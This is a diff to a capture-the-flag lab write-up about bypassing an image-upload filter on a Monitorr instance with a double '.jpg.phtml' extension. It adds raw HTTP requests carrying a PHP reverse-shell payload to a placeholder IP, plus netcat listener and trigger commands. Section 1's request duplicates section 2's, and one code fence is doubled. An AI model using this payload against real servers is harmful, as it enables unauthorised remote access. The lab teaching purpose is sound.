@@ -277,25 +277,64 @@ Analyzing network traffic on `monitorr.robyns-petshop.thm` via Browser Developer
 
 #### 1. Direct PHP Upload Rejected (Error)
 Initially, attempting to upload a standard PHP web shell (`she_ll.php`) through Burp Suite Repeater failed. The server blocked the request and returned an error stating that the file is not a valid image (`ERROR: she_ll.php is not an Image`).
+***Output***
+```bash
+POST /assets/php/upload.php HTTP/1.1
+Host: monitorr.robyns-petshop.thm
+Cookie: isHuman=1
+Content-Type: multipart/form-data; boundary=---------------------------31046105003900160576454225745
+
+-----------------------------31046105003900160576454225745
+Content-Disposition: form-data; name="fileToUpload"; filename="she_ll.jpg.phtml"
+Content-Type: image/gif
+
+GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'"); ?>
+-----------------------------31046105003900160576454225745--
+```
+
+## 📸 Proof of Concept (PoC):
+![PHP Upload Error](./PoC/Screenshot_25.png)
+
 
 
 #### 2. Bypassing Filter via `.jpg.phtml` Modification
 To bypass the upload filter, the request was modified by changing the filename to a double extension (`she_ll.jpg.phtml`). Sending this modified request successfully bypassed the validation, and the server confirmed the file upload (`File she_ll.jpg.phtml has been uploaded`).
+***Output***
+```bash
+POST /assets/php/upload.php HTTP/1.1
+Host: monitorr.robyns-petshop.thm
+Cookie: isHuman=1
+Content-Type: multipart/form-data; boundary=---------------------------31046105003900160576454225745
+
+-----------------------------31046105003900160576454225745
+Content-Disposition: form-data; name="fileToUpload"; filename="she_ll.jpg.phtml"
+Content-Type: image/gif
+
+GIF89a<?php shell_exec("/bin/bash -c 'bash -i >& /dev/tcp/<YOUR_IP>/443 0>&1'"); ?>
+-----------------------------31046105003900160576454225745--
+```
+
+
+## 📸 Proof of Concept (PoC):
+![Successful Upload via .jpg.phtml](./PoC/Screenshot_26.png)
 
 
 #### 3. Verifying & Triggering the Reverse Shell
 Navigating to the upload directory (`/assets/data/usrimg/`) confirmed that the modified file (`she_ll.jpg.phtml`) was present on the server. Clicking on the uploaded file executed the payload and triggered a reverse shell connection on the listener.
+```bash
+```bash
+# Start Netcat listener on local machine
+nc -lvnp 443
 
----
+# Trigger the uploaded payload via browser or curl
+curl -k https://robyns-petshop.thm
+```
 
+![Directory Listing and Reverse Shell Trigger](./PoC/Screenshot_27.png)
 
 
 ### 2.8 Gaining Initial Access (Reverse Shell)
 After configuring the exploit with the required `isHuman=1` cookie/proxy setup and starting a Netcat listener on port `443`, executing the exploit successfully returned a reverse shell as `www-data`:
-
-```bash
-nc -lvnp 443
-```
 
 **Shell Connection Output:**
 ```text
